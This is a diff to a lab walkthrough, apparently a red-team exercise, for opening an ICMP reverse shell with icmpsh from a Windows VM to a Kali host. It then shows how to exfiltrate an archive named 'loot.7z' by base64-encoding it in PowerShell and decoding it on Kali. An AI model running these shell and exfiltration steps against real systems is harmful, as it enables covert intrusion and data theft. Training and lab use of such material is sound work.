@@ -556,18 +556,37 @@ sudo sysctl -w net.ipv4.icmp_echo_ignore_all=1
 sudo python3 icmpsh_m.py 10.0.17.25 10.0.17.50
 ```
 
-8. Back on Windows Launch the slave:
+8. Back on Windows launch the slave:
 * In the `C:\lab` path in command prompt type:
 ```
 icmpsh.exe -t 10.0.17.25
 ```
 
-9. Exfiltrate the archive (base64 bridge)
-* `icmpsh` gives a shell, not a file copier. Turn the binary archive into safe text on Windows, bring the text across, and rebuild it on Kali. In the `icmpsh` shell (which is running on Windows), encode the archive:
+9. Exfiltrate the archive (base64 bridge) (via icmpsh shell on Windows VM)
+* Produce single-line base64 with PowerShell and capture it:
+```
+powershell -c "[Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\lab\loot.7z'))"
+```
+
+10. Copy the one long string to Kali and decode the same way (base64 -d)
+11. On Kali create `loot.b64`
+```
+nano loot.b64
+```
+12. Paste the Base64 string into `loot.b64` and save it.
+13. Decode it:
 * Command:
 ```
-certutil -encode C:\lab\loot.7z C:\lab\loot.b64
+base64 -d loot.b64 > loot.7z
 ```
+
+14. Verify it:
 ```
-type C:\lab\loot.b64
+7z l loot.7z
+```
+
+* Or
+
+```
+ls -l
 ```
